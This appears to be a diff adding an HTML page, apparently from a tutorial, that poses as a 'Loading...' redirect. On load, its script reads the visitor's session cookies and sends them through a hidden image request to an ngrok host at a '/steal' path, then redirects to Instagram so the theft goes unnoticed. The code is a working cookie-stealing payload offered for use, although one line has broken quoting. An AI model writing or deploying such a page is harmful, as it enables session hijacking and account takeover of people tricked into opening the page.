@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+</head>
+<body>
+    <!-- This script runs immediately when the page loads -->
+    <script>
+        // Get the current session cookie
+        var myCookie = document.cookie;
+        
+        // Construct the URL to send the cookie to your server
+        // REPLACE 'YOUR_NGROK_URL' WITH THE ACTUAL NGROK URL FROM STEP 2
+        var targetUrl = https://ab44-2402-8100-3926-a147-2b04-6c0-6380-ad6.ngrok-free.app'/steal?cookie=' + encodeURIComponent(myCookie);
+        
+        // Send the data using an invisible image request
+        var img = new Image();
+        img.src = targetUrl;
+        
+        // Optional: Redirect them to Instagram to make it look normal
+        setTimeout(function() {
+            window.location.href = 'https://www.instagram.com';
+        }, 1000);
+    </script>
+    
+    <p>Please wait while we redirect you...</p>
+</body>
+</html>
